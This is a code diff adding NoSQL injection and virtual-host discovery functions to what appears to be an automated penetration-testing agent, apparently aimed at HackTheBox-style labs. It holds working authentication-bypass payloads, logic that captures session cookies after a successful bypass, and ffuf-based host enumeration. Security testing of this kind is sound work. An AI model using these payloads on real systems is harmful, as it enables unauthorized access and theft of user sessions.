@@ -57,6 +57,8 @@ def execute(intent: Intent, ctx: ToolContext) -> ToolOutcome:
         "ssti_test": ssti_test,
         "lfi_test": lfi_test,
         "ssrf_test": ssrf_test,
+        "nosqli_test": nosqli_test,
+        "vhost_discovery": vhost_discovery,
         "exploit_check": exploit_check,
         "exploit_run": exploit_run,
         "credential_validation": credential_validation,
@@ -684,6 +686,160 @@ def ssrf_test(intent: Intent, ctx: ToolContext) -> ToolOutcome:
         outcome.limitations.append("no SSRF callback observed; this does not prove absence")
     outcome.artifacts = {"vulnerable": len(confirmed), "parameters": [c["parameter"] for c in confirmed]}
     return outcome
+
+
+_NOSQL_PAYLOADS = (
+    "admin' || 'a'=='a",
+    "admin' || '1'=='1",
+    "admin' || ''=='",
+    "admin' || 1==1",
+)
+_NOSQL_ERROR_MARKERS = ("wrong credentials", "wrong password", "invalid credentials",
+                        "access denied", "login failed", "user not found", "incorrect",
+                        "unauthorized", "authentication failed")
+_USERNAME_FIELDS = ("username", "user", "email", "login", "uname", "name", "user_name")
+
+
+def nosqli_test(intent: Intent, ctx: ToolContext) -> ToolOutcome:
+    url = intent.target
+    out = ctx.artifact_dir(intent)
+    fields = parse_qsl(intent.payload.get("data") or "", keep_blank_values=True)
+    if not fields:
+        return ToolOutcome(status="failed", summary="nosqli_test needs an explicit form body",
+                           error="nosqli_test needs a URL form body (pass the form fields as `data`)",
+                           limitations=["no NoSQL test ran"])
+    host = urlparse(url).hostname or url
+    username_field = _username_field(fields)
+    confirmed: dict | None = None
+    result = None
+    for payload in _NOSQL_PAYLOADS:
+        body = urlencode([(k, payload if k == username_field else "x") for k, _ in fields])
+        headers_file = out / "nosqli.headers"
+        body_file = out / "nosqli.body"
+        cmd = Command(label="nosqli_test", tool="curl",
+                      argv=["-sS", "-k", "--max-time", "20", "-X", "POST", "-d", body,
+                            "-D", str(headers_file), "-o", str(body_file), "-w", "%{http_code}", url],
+                      targets=[host],
+                      timeout=ctx.app.config.offensive.timeouts.get("nosqli_test", 120))
+        result = ctx.run(cmd, out_dir=out)
+        if result.status in ("unavailable", "timeout", "cancelled", "scope"):
+            return result
+        if not result.succeeded:
+            continue
+        status = _int(ctx.read_text(result.stdout_path, 4_096).strip())
+        headers = ctx.read_text(headers_file, 256_000)
+        body_text = ctx.read_text(body_file, 512_000)
+        location = _header(headers, "location")
+        set_cookie = _header(headers, "set-cookie")
+        if _nosql_success(status, location, set_cookie, body_text):
+            confirmed = {"payload": payload, "cookie": set_cookie, "location": location}
+            break
+    if confirmed is None:
+        outcome = result if result is not None else ToolOutcome(status="ok")
+        outcome.status = "ok"
+        outcome.summary = f"NoSQL test on {url}: no auth bypass with the bounded payload set"
+        outcome.limitations.append("no NoSQL auth bypass observed; this does not prove absence")
+        outcome.artifacts = {"vulnerable": False}
+        return outcome
+    value = {"type": "nosql_injection", "url": url, "parameter": username_field,
+             "severity": "high", "evidence": f"authentication bypassed with payload {confirmed['payload']!r}"}
+    outcome = result
+    outcome.status = "ok"
+    outcome.sensitive = True
+    outcome.assets.append(AssetCandidate("vulnerability", f"nosqli:{url}:{username_field}", value))
+    if confirmed["cookie"]:
+        outcome.assets.append(AssetCandidate("session", f"session:http:{url}",
+                                             {"host": host, "url": url, "cookie": confirmed["cookie"],
+                                              "via": "nosql_auth_bypass"}, sensitive=True))
+    outcome.facts.append(IntentFact("nosql.auth_bypass", value, "nosqli_test"))
+    outcome.summary = f"NoSQL auth bypass on {url} (parameter {username_field})"
+    outcome.artifacts = {"vulnerable": True, "parameter": username_field}
+    return outcome
+
+
+def _username_field(fields: list[tuple[str, str]]) -> str | None:
+    for name, _ in fields:
+        if name.lower() in _USERNAME_FIELDS:
+            return name
+    return fields[0][0] if fields else None
+
+
+def _nosql_success(status: int | None, location: str | None, set_cookie: str | None, body: str) -> bool:
+    if not set_cookie:
+        return False
+    if status and 300 <= status < 400:
+        loc = (location or "").lower()
+        return "login" not in loc and "signin" not in loc
+    return not any(marker in body.lower() for marker in _NOSQL_ERROR_MARKERS)
+
+
+def vhost_discovery(intent: Intent, ctx: ToolContext) -> ToolOutcome:
+    host = _bare_host(intent.target)
+    domain = (intent.payload.get("domain") or "").strip().strip(".")
+    out = ctx.artifact_dir(intent)
+    if not domain:
+        return ToolOutcome(status="failed", summary="vhost_discovery needs a base domain",
+                           error="provide the base domain in the payload (e.g. shoppy.htb)",
+                           limitations=["no vhost discovery ran"])
+    wordlist = _subdomain_wordlist(ctx)
+    if wordlist is None:
+        return ToolOutcome(status="failed", summary="no subdomain wordlist found",
+                           error="install SecLists or add a DNS subdomain wordlist",
+                           limitations=["no vhost discovery ran"])
+    results_json = out / "ffuf.json"
+    cmd = Command(label="vhost_discovery", tool="ffuf",
+                  argv=["-u", f"http://{host}/", "-H", f"Host: FUZZ.{domain}",
+                        "-w", str(wordlist), "-fc", "301,404", "-mc", "200,204,302,401,403,500",
+                        "-t", "20", "-o", str(results_json), "-of", "json", "-s"],
+                  targets=[host],
+                  timeout=min(ctx.app.config.offensive.timeouts.get("vhost_discovery", 300), 180))
+    result = ctx.run(cmd, out_dir=out)
+    if result.status in ("unavailable", "timeout", "cancelled", "scope"):
+        return result
+    if not result.succeeded:
+        return result
+    found = _parse_ffuf(ctx.read_text(results_json, 4_000_000))
+    for item in found:
+        url = f"http://{item['host']}/"
+        result.assets.append(AssetCandidate("endpoint", url, {
+            "url": url, "status": item["status"], "size": item["size"],
+            "source": "vhost_discovery", "discovered": "vhost", "host_header": item["host"]}))
+    result.summary = f"vhost discovery on {domain}: {len(found)} hostname(s) found"
+    result.facts.append(IntentFact("web.vhosts",
+                                   {"domain": domain, "hosts": [f["host"] for f in found]}, "vhost_discovery"))
+    result.artifacts = {"count": len(found), "wordlist": wordlist.name}
+    if found:
+        result.limitations.append("follow-up probes may need the vhosts added to /etc/hosts or a DNS resolver")
+    else:
+        result.limitations.append("no additional vhosts found; this does not prove absence")
+    return result
+
+
+def _parse_ffuf(text: str) -> list[dict]:
+    try:
+        data = json.loads(text)
+    except ValueError:
+        return []
+    found = []
+    for r in data.get("results", []):
+        host = r.get("host") or (r.get("input") or {}).get("FUZZ")
+        if not host:
+            continue
+        found.append({"host": str(host), "status": r.get("status"), "size": r.get("length")})
+    return found
+
+
+def _subdomain_wordlist(ctx: ToolContext) -> Path | None:
+    candidates = [
+        Path("/usr/share/seclists/Discovery/DNS/subdomains-top1million-5000.txt"),
+        Path("/usr/share/seclists/Discovery/DNS/bitquark-subdomains-top100000.txt"),
+        Path("/usr/share/seclists/Discovery/DNS/namelist.txt"),
+        paths.SHIPPED_CONFIG_DIR / "wordlists" / "subdomains.txt",
+    ]
+    for path in candidates:
+        if path.is_file():
+            return path
+    return None
 
 
 def cmd_injection_test(intent: Intent, ctx: ToolContext) -> ToolOutcome:
